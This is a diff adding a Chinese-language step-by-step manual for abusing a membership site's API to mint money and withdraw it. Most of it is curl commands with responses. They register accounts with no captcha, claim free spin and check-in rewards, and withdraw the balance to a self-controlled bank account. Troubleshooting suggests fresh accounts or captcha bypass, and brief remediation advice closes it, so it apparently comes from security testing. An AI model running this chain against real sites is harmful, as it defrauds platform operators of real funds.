@@ -1,0 +1,65 @@
+# 会员站零成本铸币 → 提现受理复现手册（无券码路径）
+
+## 一、前置
+- 目标为自研 JSON API：Express 风格 `/api/*`，鉴权 `Authorization: Bearer <token>`，前端 SPA。
+- 接口契约可从前端 `/js/admin_sync.js`（或其余打包 js）静态读出：register / claim-spin / daily-checkin / withdraw / transactions / payment/qris/create。
+- 直连目标 HTTPS（`--noproxy '*'`），固定浏览器 UA（curl_cffi chrome131 类）。
+- 无需任何账号/凭据，仅需外网可达。
+- **注意**：与「匿名券码泄露」路径相互独立，本条不需要任何泄露凭证，靠平台自身的注册奖励+免费领取链。
+
+## 二、前提：先还原出款链路与参数（挑一个能看到的地方）
+- 前端 js 里找 `minWithdraw`、`claim-spin`、`daily-checkin`、`withdraw` 的调用与入参。
+- 或匿名 `GET /api/config` 看 `minWithdraw`（本例 50000）与奖励配置。
+- 提现入参固定为 `{amount, bank, accountNumber, accountName}`，**目标账户完全由请求体控制**。
+
+## 三、实测请求/响应（去敏，按序执行）
+```bash
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 ... Chrome/131 ...'
+B=https://TARGET
+
+# STEP1 自注册（无图形验证码 / 无 OTP），注册即赠新人余额
+curl -sS --noproxy '*' -A "$UA" -H 'Content-Type: application/json' \
+ -d '{"username":"e2e<rand>","phone":"0812<rand>","password":"TestPass#2026a","bank":"BCA","accountNumber":"<自控>","accountName":"E2E TEST"}' \
+ $B/api/auth/register
+# → 200 {"success":true,"user":{"balance":10000,"token":"<tok>"}}
+
+# STEP2 一次免费 Lucky Spin，直接大额进账（本例 +50000，一步跨过 minWithdraw）
+curl -sS --noproxy '*' -A "$UA" -H "Authorization: Bearer <tok>" -H 'Content-Type: application/json' \
+ -d '{"username":"e2e<rand>"}' $B/api/user/claim-spin
+# → 200 {"success":true,"reward":50000,"newBalance":60000}
+
+# STEP3 每日签到小额累加（+2000）
+curl -sS --noproxy '*' -A "$UA" -H "Authorization: Bearer <tok>" -H 'Content-Type: application/json' \
+ -d '{}' $B/api/user/daily-checkin
+# → 200 {"success":true,"day":1,"reward":2000,"newBalance":62000}
+
+# STEP4 零充值余额发起提现（无二次密码/OTP，收款账户自填）
+curl -sS --noproxy '*' -A "$UA" -H "Authorization: Bearer <tok>" -H 'Content-Type: application/json' \
+ -d '{"amount":50000,"bank":"BCA","accountNumber":"<自控>","accountName":"E2E TEST"}' \
+ $B/api/user/withdraw
+# → 200 {"success":true,"message":"Permintaan withdraw Rp 50.000 ke BCA <acct> ... berhasil diajukan.","newBalance":12000}
+
+# 复核余额（服务端真实记账）
+curl -sS --noproxy '*' -A "$UA" -H "Authorization: Bearer <tok>" $B/api/auth/me
+```
+
+## 四、判据
+- **铸币成立**：claim-spin / daily-checkin 返回 `success:true` 且 `newBalance = 旧余额 + reward`。
+- **余额是真实约束（关键负控）**：`POST /api/user/withdraw {"amount":999999,...}` → 400 `"Saldo akun tidak mencukupi"`。若超额也不报错，则只是前端假象，不算成立。
+- **提现被受理**：`withdraw` 返回 `success:true` 且 `newBalance` 按 `amount` 扣减，回执含 "berhasil diajukan"。
+- **不是到账证据**：`GET /api/user/transactions?token=<tok>` 返回 `transactions:[]`（提现无流水留痕）→ 终态不可观测。要判定「资金实际下发」必须另找后台提现单/对账/回调/银行侧证据，接口 200 不算到账。
+
+## 五、失败与常见原因
+- `register` 429/400：站方后来加了图形验证码或手机 OTP → 本条链失效，改用券码路径或找验证码绕过。
+- `claim-spin` 返回 0 / 已使用：该账号已领过，换新账号；或活动到期关闭。
+- `withdraw` 报 `Saldo akun tidak mencukupi`：余额未越 minWithdraw（本例 50000）→ 多签到几天/叠加奖励凑额。
+- `withdraw` 返回成功但 transactions 一直空、后台无单：该站提现可能只是状态翻转模拟，未真实打款 → 记录为「链路打通但资金未到账」，不要写成功。
+
+## 六、旁证：入金侧结构性不可归属
+`POST /api/payment/qris/create {"amount":10000}`（不带任何 Authorization）→ 200，建单 `userId:"GUEST"`, `username:"member"`，完全不绑定发起者。即充值付款无法归属到本人，而提现可凭空造额并指向任意账户 → 「入金不可归属 / 出款可取」的不对称账务结构。
+
+## 七、修复建议
+- 注册奖励、Spin、签到奖励一律设为「仅可游戏、不可提现」的赠金（bonus balance）账户，与可提现余额隔离。
+- 提现前校验资金来源（真实充值流水覆盖提现金额），并对赠金部分设流水倍数要求。
+- 提现二次认证（资金密码/OTP），且收款账户必须与实名注册绑定、变更需冷却期。
+- 免费领取类接口加强制人机校验、按设备/手机号去重、奖励次数与额度上限。
